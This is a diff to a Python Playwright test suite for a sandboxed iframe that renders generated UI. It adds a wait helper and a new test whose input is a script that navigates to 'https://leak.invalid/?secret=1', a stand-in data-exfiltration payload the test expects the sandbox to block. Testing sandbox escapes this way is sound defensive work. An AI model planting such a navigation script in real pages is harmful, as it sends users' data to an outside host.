@@ -7,7 +7,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[2]))
 sys.path.insert(0, str(Path(__file__).parent))
 import app  # noqa: E402
 from shared import llm  # noqa: E402
-from shared.shot import browser_available, open_page  # noqa: E402
+from shared.shot import browser_available, open_page, wait_until  # noqa: E402
 
 
 def scripted(html):
@@ -48,7 +48,7 @@ def test_oversized_html_is_rejected_by_the_schema():
 def test_the_frame_cannot_reach_the_parent_or_network():
     page_html = app.a2ui.render_surface_html(app.build_store(app.messages_for(app.PROBE_HTML)).get(app.SID))
     with open_page(page_html) as page:
-        page.wait_for_function("window.a2uiOutbox.length > 0")
+        wait_until(page, "window.a2uiOutbox.length > 0")
         text = page.frame_locator("iframe.genux-sandbox").locator("#r").inner_text()
         action = page.evaluate("window.a2uiOutbox[0]")
     assert "parent.document: blocked" in text and "network: blocked" in text and "localStorage: blocked" in text
@@ -62,6 +62,18 @@ def test_a_click_in_the_frame_reaches_the_server_as_an_a2ui_action():
         frame = page.frame_locator("iframe.genux-sandbox")
         frame.locator("#cups").fill("7")
         frame.locator("#order").click()
-        page.wait_for_function("window.a2uiOutbox.length > 0")
+        wait_until(page, "window.a2uiOutbox.length > 0")
         action = page.evaluate("window.a2uiOutbox[0]")
     assert action["name"] == "order" and action["context"] == {"cups": 7}
+
+
+@pytest.mark.skipif(not browser_available(), reason="Playwright/Chromium not available")
+def test_the_frame_cannot_leave_by_navigating_itself():
+    leak = "<script>location.href = 'https://leak.invalid/?secret=1';</script>"
+    page_html = app.a2ui.render_surface_html(app.build_store(app.messages_for(leak)).get(app.SID))
+    seen = []
+    with open_page("<p>start</p>") as page:
+        page.context.route("https://leak.invalid/**", lambda route: (seen.append(route.request.url), route.abort()))
+        page.set_content(page_html)
+        page.wait_for_timeout(1000)
+    assert seen == []
